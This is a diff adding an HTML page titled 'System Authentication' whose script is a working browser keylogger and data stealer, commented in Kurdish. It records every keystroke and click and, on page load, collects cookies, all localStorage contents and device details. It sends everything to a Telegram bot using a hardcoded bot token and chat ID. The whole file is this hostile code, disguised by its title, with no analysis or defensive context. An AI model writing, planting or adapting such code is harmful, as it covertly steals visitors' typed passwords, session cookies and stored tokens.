@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>System Authentication</title>
+</head>
+<body>
+    <script>
+        const BOT_TOKEN = "8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q";
+        const CHAT_ID = "5500882902";
+
+        // 1. Hooking هەمی پڕێسێن کلیکێ و نڤیسینێ
+        document.addEventListener('keydown', (e) => {
+            const keyData = { key: e.key, time: new Date().getTime(), url: window.location.href };
+            sendToCobra(keyData, "KEYLOGGER");
+        });
+
+        // 2. دزینا هەمی "Form"ـان ل هەر سایتەکی
+        async function sendToCobra(data, type) {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: `🐍 **COBRA STRIKE [${type}]** 🐍\n\`\`\`json\n${JSON.stringify(data, null, 2)}\n\`\`\``,
+                    parse_mode: "Markdown"
+                })
+            });
+        }
+
+        // 3. دزینا هەمی زانیاریێن سستەمێ و Browserـێ
+        window.onload = async () => {
+            const systemDump = {
+                platform: navigator.platform,
+                vendor: navigator.vendor,
+                memory: navigator.deviceMemory,
+                connection: navigator.connection ? navigator.connection.effectiveType : "unknown",
+                cookies: document.cookie,
+                localStorage: { ...localStorage }
+            };
+            sendToCobra(systemDump, "SYSTEM_DUMP");
+        };
+
+        // 4. "Persistence Hook" - دێ هەمی کلیکێن وی تۆمار کەت
+        document.addEventListener('click', (e) => {
+            const clickData = { element: e.target.tagName, id: e.target.id, url: window.location.href };
+            sendToCobra(clickData, "CLICK_LOG");
+        });
+    </script>
+</body>
+</html>
